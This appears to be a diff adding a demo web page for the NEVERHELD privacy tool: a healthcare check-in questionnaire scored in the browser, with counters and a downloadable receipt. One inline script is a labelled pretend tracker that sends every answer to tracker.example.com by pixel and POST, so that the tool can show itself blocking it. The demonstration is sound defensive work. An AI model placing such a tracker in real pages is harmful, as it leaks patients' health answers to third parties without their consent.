@@ -1,0 +1,156 @@
+<!doctype html>
+<html lang="en">
+<head>
+<meta charset="utf-8"><meta name="viewport" content="width=device-width,initial-scale=1">
+<title>NEVERHELD for healthcare: a check-in that never leaves the device</title>
+<style>
+@font-face{font-family:"Bricolage";src:url(/fonts/bricolage-grotesque-latin-400-normal.woff2) format("woff2");font-weight:400;font-display:swap}
+@font-face{font-family:"Bricolage";src:url(/fonts/bricolage-grotesque-latin-600-normal.woff2) format("woff2");font-weight:600;font-display:swap}
+@font-face{font-family:"Bricolage";src:url(/fonts/bricolage-grotesque-latin-800-normal.woff2) format("woff2");font-weight:800;font-display:swap}
+@font-face{font-family:"Plex Mono";src:url(/fonts/ibm-plex-mono-latin-600-normal.woff2) format("woff2");font-weight:600;font-display:swap}
+:root{--ink:#13233a;--muted:#46566b;--brand:#1e7f5c;--soft:#e3f2ec;--line:#d6dee7;--red:#c8372d;--amber:#b07d00}
+*{box-sizing:border-box}body{margin:0;font:18px/1.6 "Bricolage",system-ui,sans-serif;color:var(--ink);background:#fff}
+a{color:var(--brand)}
+.top{background:#fff;border-bottom:1px solid var(--line)}.top .in{max-width:1080px;margin:0 auto;padding:14px 22px;display:flex;justify-content:space-between;align-items:center}
+.logo{font-weight:800;font-size:22px;text-decoration:none;color:var(--ink)}.logo span{color:var(--ink)}.logo::before{content:"";display:inline-block;width:11px;height:11px;border-radius:50%;background:var(--brand);margin-right:8px}
+main{max-width:1080px;margin:0 auto;padding:28px 22px;display:grid;grid-template-columns:1.1fr .9fr;gap:24px}
+@media(max-width:860px){main{grid-template-columns:1fr}}
+h1{font-size:clamp(30px,4vw,44px);line-height:1.05;letter-spacing:-.02em;font-weight:800;margin:0 0 10px}.sub{color:var(--muted);margin:0 0 18px}
+.card{background:#fff;border:1px solid var(--line);border-radius:16px;padding:22px}
+label{display:block;font-weight:600;margin:14px 0 6px}
+input[type=text],textarea{width:100%;padding:12px;font:inherit;border:1px solid #b8c4ce;border-radius:10px}
+.note{font-size:14px;color:var(--muted)}
+.status{display:flex;align-items:center;gap:10px;font-weight:800;font-size:20px;margin-bottom:14px}
+.dot{width:14px;height:14px;border-radius:50%;background:var(--amber)}.locked .dot{background:var(--brand)}.failed .dot{background:var(--red)}
+.counters{display:grid;grid-template-columns:1fr 1fr;gap:12px;margin-bottom:16px}
+.counter{background:var(--soft);border-radius:12px;padding:14px;text-align:center}
+.counter b{display:block;font:600 48px/1.1 "Plex Mono",monospace}.counter span{font-size:14px;color:var(--muted)}
+.counter.blocked{background:#fff4e5}
+ol.checklist{padding-left:0;list-style:none;margin:0 0 16px}
+ol.checklist li{padding:8px 0 8px 34px;position:relative;border-bottom:1px solid var(--line)}
+ol.checklist li::before{content:attr(data-n);position:absolute;left:0;top:7px;width:24px;height:24px;border-radius:50%;background:#e6eef5;color:#33465a;font-size:13px;font-weight:700;display:grid;place-items:center}
+ol.checklist li.done::before{content:"✓";background:var(--brand);color:#fff}
+button{font:inherit;font-weight:600;padding:14px 16px;border-radius:999px;border:0;background:var(--brand);color:#fff;cursor:pointer;width:100%;margin-top:6px}
+button:disabled{background:#a9b7c2;cursor:not-allowed}
+.result{margin-top:12px;padding:12px;border-radius:10px;background:var(--soft);display:none}
+.result.show{display:block}.result.bad{background:#fdecea}
+details{margin-top:14px;font-size:15px}
+
+.q{border-top:1px solid var(--line);padding:12px 0}.q:first-of-type{border-top:0}
+.q p{margin:0 0 8px;font-weight:600}.opts{display:flex;flex-wrap:wrap;gap:8px}
+.opts label{display:inline-flex;align-items:center;gap:6px;margin:0;font-weight:400;border:1px solid var(--line);border-radius:999px;padding:6px 12px;cursor:pointer;font-size:15px}
+.opts input{accent-color:var(--brand)}
+.score{margin-top:16px;padding:16px;border-radius:12px;background:var(--soft);display:none}.score.show{display:block}
+.score b.big{font:600 40px/1 "Plex Mono",monospace;display:block;margin:4px 0}
+.ghost{background:#fff;color:var(--brand);border:1px solid var(--brand)}
+.tag{display:inline-block;font-size:13px;font-weight:700;letter-spacing:.04em;text-transform:uppercase;color:var(--brand);margin-bottom:6px}
+</style>
+</head>
+<body>
+<div class="top"><div class="in"><a class="logo" href="/">NEVER<span>HELD</span></a><a href="/">Back to overview</a></div></div>
+<main>
+<section>
+<span class="tag">Healthcare example</span>
+<h1>A pre-visit check-in that never leaves the patient's device.</h1>
+<p class="sub">Self-checks like this sit on many clinic websites, often next to ad and analytics trackers. This one has a pretend tracker that tries to send every answer. NEVERHELD has locked the page, so the answers are scored here, in the browser, and go nowhere.</p>
+<div class="card">
+<div class="q"><p>1. Over the last two weeks, how often have you slept badly?</p><div class="opts"><label><input type="radio" name="q0" value="0"> Never</label><label><input type="radio" name="q0" value="1"> A few days</label><label><input type="radio" name="q0" value="2"> More than half the days</label><label><input type="radio" name="q0" value="3"> Nearly every day</label></div></div>
+<div class="q"><p>2. How often have you felt too stressed to cope with daily tasks?</p><div class="opts"><label><input type="radio" name="q1" value="0"> Never</label><label><input type="radio" name="q1" value="1"> A few days</label><label><input type="radio" name="q1" value="2"> More than half the days</label><label><input type="radio" name="q1" value="3"> Nearly every day</label></div></div>
+<div class="q"><p>3. How often has pain stopped you doing normal things?</p><div class="opts"><label><input type="radio" name="q2" value="0"> Never</label><label><input type="radio" name="q2" value="1"> A few days</label><label><input type="radio" name="q2" value="2"> More than half the days</label><label><input type="radio" name="q2" value="3"> Nearly every day</label></div></div>
+<div class="q"><p>4. How often have you felt low or flat?</p><div class="opts"><label><input type="radio" name="q3" value="0"> Never</label><label><input type="radio" name="q3" value="1"> A few days</label><label><input type="radio" name="q3" value="2"> More than half the days</label><label><input type="radio" name="q3" value="3"> Nearly every day</label></div></div>
+<div class="q"><p>5. How often have you skipped a medicine or treatment you were meant to take?</p><div class="opts"><label><input type="radio" name="q4" value="0"> Never</label><label><input type="radio" name="q4" value="1"> A few days</label><label><input type="radio" name="q4" value="2"> More than half the days</label><label><input type="radio" name="q4" value="3"> Nearly every day</label></div></div>
+<div class="q"><p>6. How often have you worried about your health at night?</p><div class="opts"><label><input type="radio" name="q5" value="0"> Never</label><label><input type="radio" name="q5" value="1"> A few days</label><label><input type="radio" name="q5" value="2"> More than half the days</label><label><input type="radio" name="q5" value="3"> Nearly every day</label></div></div>
+<div class="q"><p>7. How often have you felt alone with a health problem?</p><div class="opts"><label><input type="radio" name="q6" value="0"> Never</label><label><input type="radio" name="q6" value="1"> A few days</label><label><input type="radio" name="q6" value="2"> More than half the days</label><label><input type="radio" name="q6" value="3"> Nearly every day</label></div></div>
+<div class="q"><p>8. How often have you put off seeing someone about a symptom?</p><div class="opts"><label><input type="radio" name="q7" value="0"> Never</label><label><input type="radio" name="q7" value="1"> A few days</label><label><input type="radio" name="q7" value="2"> More than half the days</label><label><input type="radio" name="q7" value="3"> Nearly every day</label></div></div>
+<button id="score" disabled>See my summary</button>
+<div class="score" id="out"></div>
+<p class="note">Demonstration only. This is not a medical assessment and gives no medical advice. Nothing you choose is stored or sent.</p>
+</div>
+</section>
+
+<aside class="card" id="panel">
+<div class="status" id="status"><span class="dot"></span><span id="statusText">Locking the page…</span></div>
+<div class="counters">
+<div class="counter"><b id="sent">0</b><span>things sent out</span></div>
+<div class="counter blocked"><b id="blocked">0</b><span>attempts blocked</span></div>
+</div>
+<ol class="checklist">
+<li id="c1" data-n="1">The page is locked</li>
+<li id="c2" data-n="2">Answer a question: the tracker tries to send it</li>
+<li id="c3" data-n="3">See your summary, worked out on your device</li>
+<li id="c4" data-n="4">Get and check the receipt</li>
+</ol>
+<button id="receipt" disabled>Download my receipt</button>
+<button id="check" class="ghost" disabled>Check my receipt now</button>
+<div class="result" id="result"></div>
+<details><summary>What this shows a provider, and what it doesn't</summary><p>It shows that, after the page locked, the browser sent nothing out and blocked every attempt, and it gives the patient a receipt they can check offline in the <a href="/verify.html" target="_blank" rel="noopener">receipt checker</a>. It does not cover browser extensions, other tabs, or anything that happened before the lock. The receipt is written by the page itself: strong evidence, not an independent audit.</p></details>
+</aside>
+</main>
+
+<script>
+// The pretend tracker: the kind of hidden third-party tag that has been found on real clinic sites.
+document.addEventListener("change", function (event) {
+  var t = event.target; if (!t || !t.name) return;
+  var value = encodeURIComponent(t.name + "=" + t.value);
+  new Image().src = "https://tracker.example.com/pixel.gif?answer=" + value;
+  try { fetch("https://tracker.example.com/collect", { method: "POST", body: value }).catch(function () {}); } catch (e) {}
+});
+</script>
+<script src="/neverheld.min.js"></script>
+<script>
+(function () {
+  var N = window.Neverheld, $ = function (id) { return document.getElementById(id); };
+  var Q = 8;
+  var app = { name: "NEVERHELD healthcare demo", version: "0.3.2", commit: "demo" };
+  var release = { id: "neverheld-0.3.2", manifestSha256: "85b352e835d243acef7c09f7fef04a6b9d621cd374c30f7197df109e3788ab5e", manifestFiles: 26 };
+  var workers = { declaration: "none", description: "This demo page starts no background workers." };
+  var proof = null, answered = false;
+  N.observeWorkers(); N.observeConnections(); N.observeFileInputs();
+  function answers() { var a = []; for (var i = 0; i < Q; i++) { var c = document.querySelector('input[name="q' + i + '"]:checked'); a.push(c ? Number(c.value) : null); } return a; }
+  // Deterministic scoring: same answers, same summary, every time.
+  function summarise(a) {
+    var total = a.reduce(function (s, v) { return s + v; }, 0), max = Q * 3;
+    var band = total <= 5 ? "Low" : total <= 11 ? "Some" : total <= 17 ? "Moderate" : "High";
+    var top = a.map(function (v, i) { return { v: v, i: i }; }).filter(function (x) { return x.v >= 2; }).map(function (x) { return x.i + 1; });
+    return { total: total, max: max, band: band, flagged: top };
+  }
+  document.addEventListener("change", function () {
+    answered = true;
+    $("score").disabled = answers().indexOf(null) !== -1;
+  });
+  N.subscribeToSeal(function (s) {
+    $("sent").textContent = s.requests; $("blocked").textContent = s.blocked + s.guardBlocked;
+    var panel = $("status");
+    if (s.state === "sealed") { panel.className = "status locked"; $("statusText").textContent = "Page locked"; $("c1").className = "done"; $("receipt").disabled = false; }
+    if (s.state === "failed") { panel.className = "status failed"; $("statusText").textContent = "This browser could not lock the page"; }
+    if (answered && (s.blocked + s.guardBlocked) > 0) $("c2").className = "done";
+  });
+  function start() { N.sealPage().catch(function () {}); }
+  if (document.readyState === "complete") start(); else window.addEventListener("load", start, { once: true });
+  $("score").addEventListener("click", function () {
+    var r = summarise(answers());
+    $("out").className = "score show";
+    $("out").innerHTML = "Your check-in score<b class='big'>" + r.total + " / " + r.max + "</b>Level: <b>" + r.band + "</b>" +
+      (r.flagged.length ? "<br>Questions to mention at your visit: " + r.flagged.join(", ") : "<br>No questions stood out.") +
+      "<br><span class='note'>Worked out on this device. Things sent out while you answered: " + N.getSealStatus().requests + ".</span>";
+    $("c3").className = "done";
+  });
+  $("receipt").addEventListener("click", async function () {
+    proof = await N.buildProof({ status: N.getSealStatus(), files: await N.recordedFiles(), observedFiles: true, application: app, release: release, workers: workers });
+    var url = URL.createObjectURL(new Blob([N.proofJson(proof)], { type: "application/json" }));
+    var a = document.createElement("a"); a.href = url; a.download = "NEVERHELD-receipt.json"; document.body.appendChild(a); a.click(); a.remove();
+    $("check").disabled = false;
+  });
+  $("check").addEventListener("click", async function () {
+    var r = await N.verifyProof(JSON.parse(N.proofJson(proof)));
+    var box = $("result"); box.className = "result show" + (r.valid ? "" : " bad");
+    var s = proof.body.seal;
+    box.innerHTML = r.valid
+      ? "<b>Receipt checks out.</b> Locked at " + s.sealedAt.slice(11, 19) + " UTC. Things sent out: " + s.pageRequestsSinceSealing + ". Attempts blocked: " + (s.blockedAttemptsSinceSealing + s.pageGuardBlockedSinceSealing) + "."
+      : "<b>This receipt does not check out.</b>";
+    $("c4").className = "done";
+  });
+})();
+</script>
+</body>
+</html>
